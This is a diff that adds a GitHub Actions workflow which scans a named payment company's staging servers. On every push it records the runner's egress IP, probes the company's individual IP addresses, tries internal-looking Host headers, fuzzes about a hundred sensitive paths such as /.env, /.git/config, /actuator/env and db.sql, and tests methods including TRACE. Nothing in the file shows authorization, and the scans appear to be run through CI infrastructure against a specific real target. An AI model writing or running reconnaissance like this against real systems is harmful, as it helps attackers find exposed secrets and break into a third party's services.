@@ -1,0 +1,54 @@
+name: stg3
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          H="staging.mobbex.com"
+          echo "########## 1. FULL HEADERS (raw) ##########"
+          for u in "/" "/2.0/user/login" "/actuator/env" "/metrics"; do
+            echo "----- $u -----"
+            curl -s -D - -o /dev/null -m 15 -A "a" "https://$H$u" | tr -d '\r'
+          done
+          echo "########## 2. ALL 4 A-RECORD IPs (--resolve, / and /2.0/user/login) ##########"
+          for ip in 52.72.150.239 3.211.88.6 100.50.166.57 100.57.47.219; do
+            for u in "/" "/2.0/user/login"; do
+              out=$(curl -s -D - -o /dev/null -m 12 -A "a" --resolve "$H:443:$ip" "https://$H$u" | tr -d '\r')
+              code=$(printf '%s' "$out" | head -1)
+              srv=$(printf '%s' "$out" | grep -i '^server:')
+              cl=$(printf '%s' "$out" | grep -i '^content-length:')
+              echo "$ip $u -> $code | $srv | $cl"
+            done
+          done
+          echo "########## 3. HOST HEADER OVERRIDES (on 52.72.150.239) ##########"
+          for host in staging.mobbex.com staging-api.mobbex.com api.staging.mobbex.com api.mobbex.com www.staging.mobbex.com internal.staging.mobbex.com staging.sugaway.com api.fresapagos.com; do
+            out=$(curl -s -D - -o /dev/null -m 12 -A "a" -H "Host: $host" --resolve "$host:443:52.72.150.239" "https://$host/" 2>/dev/null | tr -d '\r')
+            code=$(printf '%s' "$out" | head -1)
+            srv=$(printf '%s' "$out" | grep -i '^server:')
+            cl=$(printf '%s' "$out" | grep -i '^content-length:')
+            echo "$host -> $code | $srv | $cl"
+          done
+          echo "########## 4. WIDE PATH FUZZ (looking for any NON-awselb / non-404-len0) ##########"
+          P="/ /2.0/user/login /2.0/sessions/validate/pin /p/entity /p/checkout /p/cashout /console/ /console/login /api/v1 /api/v2 /v1/user /v2/user /user/login /sessions /sessions/validate/pin /login/passwordless /user/login/passwordless /openapi.json /swagger.json /api-docs /docs /redoc /graphql /health /healthz /livez /readyz /status /version /info /metrics /prometheus /actuator /actuator/health /actuator/env /actuator/beans /actuator/mappings /debug /debug/pprof /env /config /config.json /.env /.git/config /.git/HEAD /.svn/entries /server-status /phpinfo.php /test /tmp /backup /backup.zip /db.sql /.well-known/security.txt /robots.txt /sitemap.xml /favicon.ico /index.html /main.js /app.js /bundle.js /static/ /assets/ /public/ /web/ /admin /administrator /manage /management /panel /dashboard /signin /signup /register /auth /oauth /token /api/token /webhook /callback /return /p /r /u /c /s /m /x /_health /_status /internal /private /dev /test/ /staging/ /stg/ /uat/ /qa/"
+          for u in $P; do
+            out=$(curl -s -D - -o /dev/null -m 10 -A "a" "https://$H$u" | tr -d '\r')
+            code=$(printf '%s' "$out" | head -1 | awk '{print $2}')
+            srv=$(printf '%s' "$out" | grep -i '^server:' | grep -oi awselb)
+            cl=$(printf '%s' "$out" | grep -i '^content-length:' | awk '{print $2}')
+            if [ "$srv" != "awselb" ] || [ "$cl" != "0" ]; then
+              echo "*** HIT code=$code srv=${srv:-NONE} cl=$cl  $u"
+            fi
+          done
+          echo "########## 5. METHODS ##########"
+          for m in OPTIONS HEAD POST PUT TRACE; do
+            out=$(curl -s -D - -o /dev/null -m 10 -A "a" -X $m "https://$H/2.0/user/login" | tr -d '\r')
+            echo "$m /2.0/user/login -> $(printf '%s' "$out" | head -1)"
+          done
+          true
